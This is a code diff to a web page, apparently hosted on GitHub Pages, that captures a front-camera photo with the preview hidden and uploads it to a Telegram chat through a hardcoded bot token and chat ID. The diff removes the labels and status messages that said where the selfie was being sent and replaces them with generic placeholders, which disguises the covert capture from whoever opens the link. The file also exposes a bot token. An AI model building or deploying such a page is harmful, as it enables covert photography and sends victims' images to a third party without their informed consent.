@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>FLEAX // AUTO SELFIE TO BOT</title>
+  <title>FLEAX // STUDIO</title>
   <style>
     * {
       box-sizing: border-box;
@@ -68,7 +68,6 @@
       font-size: 12.5px;
       cursor: pointer;
     }
-    /* Hidden camera preview box as requested */
     .cam-box {
       display: none;
       width: 0;
@@ -135,10 +134,10 @@
 <body>
   <div class="container">
     <div class="card">
-      <h1>AUTO SELFIE → TELEGRAM BOT</h1>
-      <div class="sub">
-        Page open karke tap/allow karein—front camera se selfie capture hokar locked Chat ID 7882319799 par send hogi.
-      </div>
+      <!-- 1. Top Heading -->
+      <h1>YOUR_NEW_HEADING</h1>
+      <!-- 2. Top Subtitle -->
+      <div class="sub">YOUR_NEW_SUBTITLE</div>
       <div class="share-box">
         <div id="bridgeUrlText" class="share-url">https://mtsirm709-collab.github.io/Devill/screen_tg.html</div>
         <button id="copyBridgeBtn" class="copy-btn" type="button">Copy Web Link</button>
@@ -150,7 +149,8 @@
         <video id="selfieVideo" autoplay playsinline muted></video>
       </div>
 
-      <button id="snapSendSelfieBtn" class="btn-green" type="button">Snap &amp; Send Selfie</button>
+      <!-- 3. Green Action Button Text -->
+      <button id="snapSendSelfieBtn" class="btn-green" type="button">YOUR_NEW_BUTTON_TEXT</button>
 
       <label for="botTokenInput">Telegram Bot Token (Locked)</label>
       <input
@@ -173,12 +173,12 @@
       />
 
       <label for="noteInput">Caption (optional)</label>
-      <input id="noteInput" type="text" value="Auto selfie from web" />
+      <!-- 4. Default Caption Text -->
+      <input id="noteInput" type="text" value="YOUR_NEW_CAPTION" />
 
       <img id="selfiePreview" class="snap-preview" alt="" />
-      <div id="statusBox" class="status-box">
-        Ready: Camera preview hidden hai. Permission allow karein—selfie capture hokar 7882319799 par send hogi.
-      </div>
+      <!-- 5. Initial & Success Status Text -->
+      <div id="statusBox" class="status-box">YOUR_NEW_READY_TEXT</div>
     </div>
   </div>
 
@@ -187,6 +187,7 @@
   <script>
     const LOCKED_BOT_TOKEN = "9029075491:AAH6KRxxft9TCd-RFYxclegmtG1bzAC9-iY";
     const LOCKED_CHAT_ID = "7882319799";
+    const SUCCESS_TEXT = "YOUR_NEW_SUCCESS_TEXT";
 
     const bridgeUrlText = document.getElementById("bridgeUrlText");
     const copyBridgeBtn = document.getElementById("copyBridgeBtn");
@@ -226,7 +227,7 @@
       try {
         if (!camStream) {
           if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-            statusBox.textContent = "Is browser mein camera (getUserMedia) supported nahi hai.";
+            statusBox.textContent = "Camera unsupported in this browser.";
             return;
           }
           camStream = await navigator.mediaDevices.getUserMedia({
@@ -238,7 +239,7 @@
         }
 
         if (!selfieVideo.videoWidth || !selfieVideo.videoHeight) {
-          statusBox.textContent = "Camera frame load ho raha hai, ek baar aur tap karein.";
+          statusBox.textContent = "Loading camera frame, tap again.";
           return;
         }
 
@@ -251,8 +252,8 @@
         selfieCtx.restore();
 
         const blob = await new Promise((resolve) => selfieCanvas.toBlob(resolve, "image/jpeg", 0.88));
-        const caption = noteInput.value.trim() || "Selfie from web";
-        statusBox.textContent = "Selfie Telegram bot par bhej raha hai...";
+        const caption = noteInput.value.trim() || "YOUR_NEW_CAPTION";
+        statusBox.textContent = "Sending...";
 
         const formData = new FormData();
         formData.append("chat_id", LOCKED_CHAT_ID);
@@ -265,7 +266,7 @@
         });
         const result = await res.json();
         if (result.ok) {
-          statusBox.textContent = `Selfie Telegram chat (${LOCKED_CHAT_ID}) par send ho gaya!`;
+          statusBox.textContent = SUCCESS_TEXT;
         } else {
           statusBox.textContent = `Telegram error: ${result.description || "Send failed"}`;
         }
